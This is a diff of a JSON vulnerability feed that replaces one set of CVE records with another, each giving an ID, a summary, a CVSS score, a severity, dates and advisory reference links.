-        "http://marc.info/?l=bugtraq&m=108966465302107&w=2",
-        "http://www.securityfocus.com/bid/10700"
+        "http://distro.conectiva.com.br/atualizacoes/?id=a&anuncio=000872",
+        "http://lists.apple.com/archives/security-announce/2004/Oct/msg00000.html",
+        "http://marc.info/?l=bugtraq&m=109760654431316&w=2",
+        "http://sunsolve.sun.com/search/document.do?assetkey=1-26-57646-1",
+        "http://sunsolve.sun.com/search/document.do?assetkey=1-66-201005-1"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2001-1389",
-      "summary": "Multiple vulnerabilities in xinetd 2.3.0 and earlier, and additional variants until 2.3.3, may allow remote attackers to cause a denial of service or execute arbitrary code, primarily via buffer overflows or improper NULL termination.",
+      "id": "CVE-2004-0573",
+      "summary": "Buffer overflow in the converter for Microsoft WordPerfect 5.x on Office 2000, Office XP, Office 2003, and Works Suites 2001 through 2004 allows remote attackers to execute arbitrary code via a malicious document or website.",
       "cvssScore": 7.5,
       "severity": "High",
-      "published": "2001-08-29",
+      "published": "2004-09-28",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://download.immunix.org/ImmunixOS/7.0/updates/IMNX-2001-70-033-01",
-        "http://marc.info/?l=bugtraq&m=99913751525583&w=2",
-        "http://rhn.redhat.com/errata/RHSA-2001-109.html",
-        "http://www.linux-mandrake.com/en/security/2001/MDKSA-2001-076.php3",
-        "http://www.securityfocus.com/bid/3257"
+        "http://marc.info/?l=bugtraq&m=109519646030906&w=2",
+        "http://secunia.com/advisories/12529",
+        "http://securitytracker.com/id?1011249",
+        "http://securitytracker.com/id?1011250",
+        "http://securitytracker.com/id?1011251"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-0925",
-      "summary": "Format string vulnerability in mmsyslog function allows remote attackers to execute arbitrary code via (1) the USER command to mmpop3d for mmmail 0.0.13 and earlier, (2) the HELO command to mmsmtpd for mmmail 0.0.13 and earlier, or (3) the USER command to mmftpd 0.0.7 and earlier.",
+      "id": "CVE-2001-0935",
+      "summary": "Vulnerability in wu-ftpd 2.6.0, and possibly earlier versions, which is unrelated to the ftpglob bug described in CVE-2001-0550.",
       "cvssScore": 7.5,
       "severity": "High",
-      "published": "2002-10-04",
+      "published": "2001-11-28",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2002-06/0095.html",
-        "http://mmondor.gobot.ca/software/linux/mmftpd-changelog.txt",
-        "http://mmondor.gobot.ca/software/linux/mmmail-changelog.txt",
-        "http://online.securityfocus.com/archive/1/276523",
-        "http://www.iss.net/security_center/static/9336.php"
+        "http://www.novell.com/linux/security/advisories/2001_043_wuftpd_txt.html",
+        "http://www.novell.com/linux/security/advisories/2001_043_wuftpd_txt.html"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-0926",
-      "summary": "Directory traversal vulnerability in Wolfram Research webMathematica 1.0.0 and 1.0.0.1 allows remote attackers to read arbitrary files via a .. (dot dot) in the MSPStoreID parameter.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2002-10-04",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2002-06/0174.html",
-        "http://support.wolfram.com/webmathematica/security/fileaccess.html",
-        "http://www.iss.net/security_center/static/9373.php",
-        "http://www.kb.cert.org/vuls/id/664323",
-        "http://www.securityfocus.com/bid/5035"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-2079",
-      "summary": "Red-M Red-Alert 2.7.5 with software 3.1 build 24 binds authentication to IP addresses, which allows remote attackers to bypass authentication by connecting from the same IP address as an active authenticated user.",
+      "id": "CVE-2003-1213",
+      "summary": "The default installation of MaxWebPortal 1.30 stores the portal database under the web document root with insecure access control, which allows remote attackers to obtain sensitive information via a direct request to database/db2000.mdb.",
       "cvssScore": 7.5,
       "severity": "High",
-      "published": "2004-02-09",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://genhex.org/releases/031003.txt",
-        "http://marc.info/?l=full-disclosure&m=107635119005407&w=2",
-        "http://securitytracker.com/id?1009001",
-        "http://www.osvdb.org/3952",
-        "http://www.securiteam.com/securitynews/5SP0C0KC0A.html"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-1727",
-      "summary": "BadBlue 2.5 allows remote attackers to cause a denial of service (refuse HTTP connections) via a large number of connections from the same IP address.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2004-08-20",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=109309119502208&w=2",
-        "http://secunia.com/advisories/12346",
-        "http://www.gulftech.org/?node=research&article_id=00043-08202004",
-        "http://www.securityfocus.com/bid/10983",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/17064"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-0334",
-      "summary": "InnoMedia VideoPhone allows remote attackers to bypass Basic Authorization via an HTTP request to (1) videophone_admindetail.asp, (2) videophone_syscfg.asp, (3) videophone_upgrade.asp, or (4) videophone_sysctrl.asp that contains a trailing / (slash).  NOTE: the original report mentioned AXIS 2100 Network Camera, but this was likely a cut-and-paste error.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2004-11-23",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=107799556111784&w=2",
-        "http://securitytracker.com/alerts/2004/Mar/1009522.html",
-        "http://www.osvdb.org/4809",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/15636",
-        "http://marc.info/?l=bugtraq&m=107799556111784&w=2"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2003-1443",
-      "summary": "Kaspersky Antivirus (KAV) 4.0.9.0 does not detect viruses in files with MS-DOS device names in their filenames, which allows local users to bypass virus protection, as demonstrated using aux.vbs and aux.com.",
-      "cvssScore": 4.4,
-      "severity": "Medium",
       "published": "2003-12-31",
       "modified": null,
-      "cwe": "CWE-20",
+      "cwe": null,
       "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2003-02/0130.html",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/11292",
-        "http://archives.neohapsis.com/archives/bugtraq/2003-02/0130.html",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/11292"
+        "http://archives.neohapsis.com/archives/bugtraq/2003-06/0048.html",
+        "http://secunia.com/advisories/8979",
+        "http://www.securityfocus.com/bid/7837",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/12279",
+        "http://archives.neohapsis.com/archives/bugtraq/2003-06/0048.html"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2004-1756",
-      "summary": "BEA WebLogic Server and WebLogic Express 8.1 SP2 and earlier, and 7.0 SP4 and earlier, when using 2-way SSL with a custom trust manager, may accept a certificate chain even if the trust manager rejects it, which allows remote attackers to spoof other users or servers.",
-      "cvssScore": 5,
+      "id": "CVE-2026-88886",
+      "summary": "Renovate is a dependency update automation tool. In versions before 44.14.7 (and in Mend Renovate CE/EE distributions before 15.4.0, and the mend-renovate-enterprise-edition Helm chart before 10.4.0), the manager/gradle-wrapper module does not escape the distributionUrl value read from a repository's gradle/wrapper/gradle-wrapper.properties file before invoking the Gradle Wrapper CLI. In self-hosted deployments configured with binarySource=docker and allowedUnsafeExecutions=['gradleWrapper', ...], a repository that supplies a crafted distributionUrl (for example, appending a shell metacharacter and command) can cause arbitrary commands to be executed as the Renovate user when Renovate processes a Gradle Wrapper update. The issue is fixed in Renovate 44.14.7; as a workaround, remove 'gradleWrapper' from allowedUnsafeExecutions.",
+      "cvssScore": 6.1,
       "severity": "Medium",
-      "published": "2004-04-13",
-      "modified": null,
+      "published": "2026-09-10",
+      "modified": "2026-09-10",
       "cwe": null,
       "references": [
-        "http://dev2dev.bea.com/resourcelibrary/advisoriesnotifications/BEA04_54.00.jsp",
-        "http://secunia.com/advisories/11358",
-        "http://securitytracker.com/id?1009765",
-        "http://www.kb.cert.org/vuls/id/566390",
-        "http://www.securityfocus.com/bid/10132"
+        "https://github.com/renovatebot/renovate/security/advisories/GHSA-7chm-46wx-888m",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-88886",
+        "https://www.vulncheck.com/advisories/renovate-before-44.14.7-command-injection-via-gradle-wrapper"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2001-0142",
-      "summary": "squid 2.3 and earlier allows local users to overwrite arbitrary files via a symlink attack in some configurations.",
-      "cvssScore": 1.2,
-      "severity": "Low",
-      "published": "2001-03-12",
+      "id": "CVE-2004-1622",
+      "summary": "SQL injection vulnerability in dosearch.php in UBB.threads 3.4.x allows remote attackers to execute arbitrary SQL statements via the Name parameter.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2004-10-21",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2001-01/0212.html",
-        "http://marc.info/?l=bugtraq&m=97916374410647&w=2",
-        "http://www.debian.org/security/2001/dsa-019",
-        "http://www.linux-mandrake.com/en/security/2001/MDKSA-2001-003.php3",
-        "http://www.securityfocus.com/bid/2184"
+        "http://marc.info/?l=bugtraq&m=109839925207038&w=2",
+        "http://www.securityfocus.com/bid/11502",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/17821",
+        "http://marc.info/?l=bugtraq&m=109839925207038&w=2",
+        "http://www.securityfocus.com/bid/11502"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2001-0143",
-      "summary": "vpop3d program in linuxconf 1.23r and earlier allows local users to overwrite arbitrary files via a symlink attack.",
-      "cvssScore": 1.2,
-      "severity": "Low",
-      "published": "2001-03-12",
+      "id": "CVE-2004-1624",
+      "summary": "Carbon Copy 6.0.5257 does not drop system privileges when opening external programs through the help topic interface, which allows local users to gain privileges via (1) the help topic interface in CCW32.exe, which launches Notepad, or (2) the help button in the Carbon Copy Scheduler (CCSched.exe).",
+      "cvssScore": 7.2,
+      "severity": "High",
+      "published": "2004-10-21",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://marc.info/?l=bugtraq&m=97916374410647&w=2",
-        "http://www.linux-mandrake.com/en/security/2001/MDKSA-2001-011.php3",
-        "http://www.securityfocus.com/bid/2186",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5923",
-        "http://marc.info/?l=bugtraq&m=97916374410647&w=2"
+        "http://marc.info/?l=bugtraq&m=109846296406459&w=2",
+        "http://secunia.com/advisories/12962",
+        "http://www.securityfocus.com/bid/11500",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/17838",
+        "http://marc.info/?l=bugtraq&m=109846296406459&w=2"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2001-0680",
-      "summary": "Directory traversal vulnerability in ftpd in QPC QVT/Net 4.0 and AVT/Term 5.0 allows a remote attacker to traverse directories on the web server via a \"dot dot\" attack in a LIST (ls) command.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2001-09-20",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://online.securityfocus.com/archive/1/216555",
-        "http://www.osvdb.org/1794",
-        "http://www.osvdb.org/4050",
-        "http://www.securityfocus.com/archive/1/176712",
-        "http://www.securityfocus.com/bid/2618"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-1725",
-      "summary": "phpimageview.php in PHPImageView 1.0 allows remote attackers to obtain sensitive information via the pw=show option, which invokes the phpinfo function.",
-      "cvssScore": 5,
+      "id": "CVE-2002-1829",
+      "summary": "Cross-site scripting (XSS) vulnerability in codeparse.php in Open Bulletin Board (OpenBB) 1.0.0 RC3 allows remote attackers to inject arbitrary web script or HTML via (1) myhome.php, (2) an onerror attribute in an IMG tag (a variant of CVE-2002-0330), or (3) a glow tag.",
+      "cvssScore": 4.3,
       "severity": "Medium",
       "published": "2002-12-31",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://online.securityfocus.com/archive/82/270970/2002-12-21/2002-12-27/2",
-        "http://www.ifrance.com/kitetoua/tuto/5holes4.txt",
-        "http://www.securityfocus.com/bid/4668",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/9001",
-        "http://online.securityfocus.com/archive/82/270970/2002-12-21/2002-12-27/2"
+        "http://marc.info/?l=vuln-dev&m=102221487407632&w=2",
+        "http://www.securityfocus.com/bid/4819",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/9160",
+        "http://marc.info/?l=vuln-dev&m=102221487407632&w=2",
+        "http://www.securityfocus.com/bid/4819"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-1726",
-      "summary": "secure_inc.php in PhotoDB 1.4 allows remote attackers to bypass authentication via a URL with a large Time parameter, non-empty rmtusername and rmtpassword parameter, and an accesslevel parameter that is lower than the access level of the requested page.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2002-12-31",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://online.securityfocus.com/archive/82/270970",
-        "http://www.ifrance.com/kitetoua/tuto/5holes4.txt",
-        "http://www.securityfocus.com/bid/4669",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/9002",
-        "http://online.securityfocus.com/archive/82/270970"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2001-0130",
-      "summary": "Buffer overflow in HTML parser of the Lotus R5 Domino Server before 5.06, and Domino Client before 5.05, allows remote attackers to cause a denial of service and possibly execute arbitrary commands via a malformed font size specifier.",
-      "cvssScore": 10,
-      "severity": "Critical",
-      "published": "2001-03-12",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://service1.symantec.com/sarc/sarc.nsf/info/html/Lotus.Domino.Denial.of.Service.Malformed.HTML.Email.html",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6207",
-        "http://service1.symantec.com/sarc/sarc.nsf/info/html/Lotus.Domino.Denial.of.Service.Malformed.HTML.Email.html",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6207"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2001-0131",
-      "summary": "htpasswd and htdigest in Apache 2.0a9, 1.3.14, and others allows local users to overwrite arbitrary files via a symlink attack.",
-      "cvssScore": 3.3,
-      "severity": "Low",
-      "published": "2001-03-12",
-      "modified": null,
-      "cwe": "CWE-59",
-      "references": [
-        "http://marc.info/?l=bugtraq&m=97916374410647&w=2",
-        "http://www.debian.org/security/2001/dsa-021",
-        "http://www.securityfocus.com/bid/2182",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5926",
-        "http://marc.info/?l=bugtraq&m=97916374410647&w=2"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2001-0132",
-      "summary": "Interscan VirusWall 3.6.x and earlier follows symbolic links when uninstalling the product, which allows local users to overwrite arbitrary files via a symlink attack.",
-      "cvssScore": 1.2,
-      "severity": "Low",
-      "published": "2001-03-12",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2001-01/0235.html",
-        "http://www.securityfocus.com/bid/2213",
-        "http://archives.neohapsis.com/archives/bugtraq/2001-01/0235.html",
-        "http://www.securityfocus.com/bid/2213"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-84047",
-      "summary": "The Album Cover Finder WordPress plugin through 0.7.0 does not properly sanitize and escape a parameter before using it in a SQL query, allowing unauthenticated users to perform SQL injection attacks.",
-      "cvssScore": 5.7,
+      "id": "CVE-2002-0759",
+      "summary": "bzip2 before 1.0.2 in FreeBSD 4.5 and earlier, OpenLinux 3.1 and 3.1.1, and possibly other operating systems, does not use the O_EXCL flag to create files during decompression and does not warn the user if an existing file would be overwritten, which could allow attackers to overwrite files via a bzip2 archive.",
+      "cvssScore": 5,
       "severity": "Medium",
-      "published": "2026-09-12",
-      "modified": "2026-09-12",
+      "published": "2002-08-12",
+      "modified": null,
       "cwe": null,
       "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-84047",
-        "https://wpscan.com/vulnerability/eebacbae-4b25-45b5-96d9-f5ba28dfd825"
+        "ftp://ftp.caldera.com/pub/security/OpenLinux/CSSA-2002-039.0.txt",
+        "ftp://ftp.freebsd.org/pub/FreeBSD/CERT/advisories/FreeBSD-SA-02:25.bzip2.asc",
+        "http://www.iss.net/security_center/static/9126.php",
+        "http://www.securityfocus.com/bid/4774",
+        "ftp://ftp.caldera.com/pub/security/OpenLinux/CSSA-2002-039.0.txt"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-1999-1523",
-      "summary": "Buffer overflow in Sambar Web Server 4.2.1 allows remote attackers to cause a denial of service, and possibly execute arbitrary commands, via a long HTTP GET request.",
+      "id": "CVE-2002-0719",
+      "summary": "SQL injection vulnerability in the function that services for Microsoft Content Management Server (MCMS) 2001 allows remote attackers to execute arbitrary commands via an MCMS resource request for image files or other files.",
       "cvssScore": 7.5,
       "severity": "High",
-      "published": "1999-10-04",
+      "published": "2002-08-12",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://marc.info/?l=bugtraq&m=93901161727373&w=2",
-        "http://marc.info/?l=bugtraq&m=93941351229256&w=2",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/1672",
-        "http://marc.info/?l=bugtraq&m=93901161727373&w=2",
-        "http://marc.info/?l=bugtraq&m=93941351229256&w=2"
+        "http://www.iss.net/security_center/static/9785.php",
+        "http://www.securityfocus.com/bid/5422",
+        "https://docs.microsoft.com/en-us/security-updates/securitybulletins/2002/ms02-041",
+        "http://www.iss.net/security_center/static/9785.php",
+        "http://www.securityfocus.com/bid/5422"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-1999-1540",
-      "summary": "shell-lock in Cactus Software Shell Lock uses weak encryption (trivial encoding) which allows attackers to easily decrypt and obtain the source code.",
-      "cvssScore": 2.1,
-      "severity": "Low",
-      "published": "1999-10-04",
+      "id": "CVE-2002-0728",
+      "summary": "Buffer overflow in the progressive reader for libpng 1.2.x before 1.2.4, and 1.0.x before 1.0.14, allows attackers to cause a denial of service (crash) via a PNG data stream that has more IDAT data than indicated by the IHDR chunk.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2002-08-12",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://marc.info/?l=bugtraq&m=93916168802365&w=2",
-        "http://www.atstake.com/research/advisories/1999/shell-lock.txt",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/3356",
-        "http://marc.info/?l=bugtraq&m=93916168802365&w=2",
-        "http://www.atstake.com/research/advisories/1999/shell-lock.txt"
+        "ftp://swrinde.nde.swri.edu/pub/png-group/archives/png-list.200207",
+        "http://distro.conectiva.com.br/atualizacoes/?id=a&anuncio=000512",
+        "http://rhn.redhat.com/errata/RHSA-2002-152.html",
+        "http://www.debian.org/security/2002/dsa-140",
+        "http://www.linux-mandrake.com/en/security/2002/MDKSA-2002-049.php"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-1999-1541",
-      "summary": "shell-lock in Cactus Software Shell Lock allows local users to read or modify decoded shell files before they are executed, via a symlink attack on a temporary file.",
-      "cvssScore": 7.2,
+      "id": "CVE-2002-0729",
+      "summary": "Microsoft SQL Server 2000 allows remote attackers to cause a denial of service via a malformed 0x08 packet that is missing a colon separator.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2002-08-12",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=102760196931518&w=2",
+        "http://marc.info/?l=ntbugtraq&m=102760479902411&w=2",
+        "http://marc.info/?l=bugtraq&m=102760196931518&w=2",
+        "http://marc.info/?l=ntbugtraq&m=102760479902411&w=2"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-0085",
+      "summary": "Hotmail does not properly filter JavaScript code from a user's mailbox, which allows a remote attacker to execute code via the LOWSRC or DYNRC parameters in the IMG tag.",
+      "cvssScore": 7.5,
       "severity": "High",
-      "published": "1999-10-04",
+      "published": "2000-01-04",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://marc.info/?l=bugtraq&m=93916168802365&w=2",
-        "http://www.atstake.com/research/advisories/1999/shell-lock.txt",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/3358",
-        "http://marc.info/?l=bugtraq&m=93916168802365&w=2",
-        "http://www.atstake.com/research/advisories/1999/shell-lock.txt"
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-2000-0085",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-2000-0085"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-1999-1542",
-      "summary": "RPMMail before 1.4 allows remote attackers to execute commands via an e-mail message with shell metacharacters in the \"MAIL FROM\" command.",
+      "id": "CVE-2002-0297",
+      "summary": "Buffer overflow in ScriptEase MiniWeb Server 0.95 allows remote attackers to cause a denial of service (crash) and possibly execute arbitrary code via a long URL in an HTTP request.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2002-05-31",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=101415883727615&w=2",
+        "http://www.securityfocus.com/bid/4128",
+        "http://marc.info/?l=bugtraq&m=101415883727615&w=2",
+        "http://www.securityfocus.com/bid/4128"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2003-1562",
+      "summary": "sshd in OpenSSH 3.6.1p2 and earlier, when PermitRootLogin is disabled and using PAM keyboard-interactive authentication, does not insert a delay after a root login attempt with the correct password, which makes it easier for remote attackers to use timing differences to determine if the password step of a multi-step authentication is successful, a different vulnerability than CVE-2003-0190.",
+      "cvssScore": 7.6,
+      "severity": "High",
+      "published": "2003-12-31",
+      "modified": null,
+      "cwe": "CWE-362",
+      "references": [
+        "http://bugs.debian.org/cgi-bin/bugreport.cgi?bug=248747",
+        "http://www.securityfocus.com/archive/1/320153",
+        "http://www.securityfocus.com/archive/1/320302",
+        "http://www.securityfocus.com/archive/1/320440",
+        "http://www.securityfocus.com/bid/7482"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2003-1563",
+      "summary": "Sun Cluster 2.2 through 3.2 for Oracle Parallel Server / Real Application Clusters (OPS/RAC) allows local users to cause a denial of service (cluster node panic or abort) by launching a daemon listening on a TCP port that would otherwise be used by the Distributed Lock Manager (DLM), possibly involving this daemon responding in a manner that spoofs a cluster reconfiguration.",
+      "cvssScore": 4,
+      "severity": "Medium",
+      "published": "2003-12-31",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://sunsolve.sun.com/search/document.do?assetkey=1-26-101393-1",
+        "http://sunsolve.sun.com/search/document.do?assetkey=1-26-200810-1",
+        "http://www.auscert.org.au/render.html?it=3672",
+        "http://www.auscert.org.au/render.html?it=3672",
+        "http://www.auscert.org.au/render.html?it=3672"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-0698",
+      "summary": "Minicom 1.82.1 and earlier on some Linux systems allows local users to create arbitrary files owned by the uucp user via a symlink attack.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2000-10-20",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.securityfocus.com/archive/1/77361",
+        "http://www.securityfocus.com/bid/1599",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5151",
+        "http://www.securityfocus.com/archive/1/77361",
+        "http://www.securityfocus.com/bid/1599"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-0699",
+      "summary": "Format string vulnerability in ftpd in HP-UX 10.20 allows remote attackers to cause a denial of service or execute arbitrary commands via format strings in the PASS command.",
       "cvssScore": 10,
       "severity": "Critical",
-      "published": "1999-10-04",
+      "published": "2000-10-20",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://marc.info/?l=bugtraq&m=93915641729415&w=2",
-        "http://marc.info/?l=bugtraq&m=93923853105687&w=2",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/3353",
-        "http://marc.info/?l=bugtraq&m=93915641729415&w=2",
-        "http://marc.info/?l=bugtraq&m=93923853105687&w=2"
+        "http://archives.neohapsis.com/archives/bugtraq/2000-08/0028.html",
+        "http://www.securityfocus.com/bid/1560",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-08/0028.html",
+        "http://www.securityfocus.com/bid/1560"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-1999-1371",
-      "summary": "Buffer overflow in /usr/bin/write in Solaris 2.6 and 7 allows local users to gain privileges via a long string in the terminal name argument.",
-      "cvssScore": 7.2,
+      "id": "CVE-2004-1519",
+      "summary": "SQL injection vulnerability in bug.php in phpBugTracker 0.9.1 allows remote attackers to execute arbitrary SQL commands via (1) the bug_id parameter in a viewvotes operation or (2) the project parameter in an add operation.",
+      "cvssScore": 7.5,
       "severity": "High",
-      "published": "1999-03-08",
+      "published": "2004-12-31",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://marc.info/?l=bugtraq&m=92100752221493&w=2",
-        "http://www.securiteam.com/exploits/5ZP0O1P35O.html",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/7546",
-        "http://marc.info/?l=bugtraq&m=92100752221493&w=2",
-        "http://www.securiteam.com/exploits/5ZP0O1P35O.html"
+        "http://marc.info/?l=bugtraq&m=110029315521568&w=2",
+        "http://marc.info/?l=bugtraq&m=110037345428403&w=2",
+        "http://marc.info/?l=bugtraq&m=110037408101974&w=2",
+        "http://www.osvdb.org/displayvuln.php?osvdb_id=11718",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/18053"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2004-1520",
+      "summary": "Stack-based buffer overflow in IPSwitch IMail 8.13 allows remote authenticated users to execute arbitrary code via a long IMAP DELETE command.",
+      "cvssScore": 4.6,
+      "severity": "Medium",
+      "published": "2004-12-31",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=110037283803560&w=2",
+        "http://secunia.com/advisories/13200",
+        "http://www.securityfocus.com/bid/11675",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/18058",
+        "http://marc.info/?l=bugtraq&m=110037283803560&w=2"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2004-1521",
+      "summary": "Eudora 6.2.0.14 does not issue a warning when a user forwards an e-mail message that contains base64 or quoted-printable encoded attachments, which makes it easier for remote attackers to read arbitrary files via spoofed \"Converted\" headers.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2004-12-31",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=110037078519691&w=2",
+        "http://marc.info/?l=ntbugtraq&m=110053102601655&w=2",
+        "http://packetstormsecurity.nl/0411-exploits/eudora62014.txt",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/18064",
+        "http://marc.info/?l=bugtraq&m=110037078519691&w=2"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2004-1522",
+      "summary": "Format string vulnerability in Army Men RTS 1.0 allows remote attackers to cause a denial of service (application crash) via a nickname that contains format strings.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2004-12-31",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://lists.grok.org.uk/pipermail/full-disclosure/2004-November/028757.html",
+        "http://marc.info/?l=bugtraq&m=110053709800174&w=2",
+        "http://secunia.com/advisories/13186",
+        "http://www.securityfocus.com/bid/11679",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/18065"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-0971",
+      "summary": "Vulnerability in VNC, TightVNC, and TridiaVNC allows local users to execute arbitrary code as LocalSystem by using the Win32 Messaging System to bypass the VNC GUI and access the \"Add new clients\" dialogue box.",
+      "cvssScore": 4.6,
+      "severity": "Medium",
+      "published": "2002-09-24",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=102994289123085&w=2",
+        "http://www.iss.net/security_center/static/9979.php",
+        "http://www.securityfocus.com/bid/5530",
+        "http://marc.info/?l=bugtraq&m=102994289123085&w=2",
+        "http://www.iss.net/security_center/static/9979.php"
       ],
       "vulnerableProducts": [],
       "isExploited": false
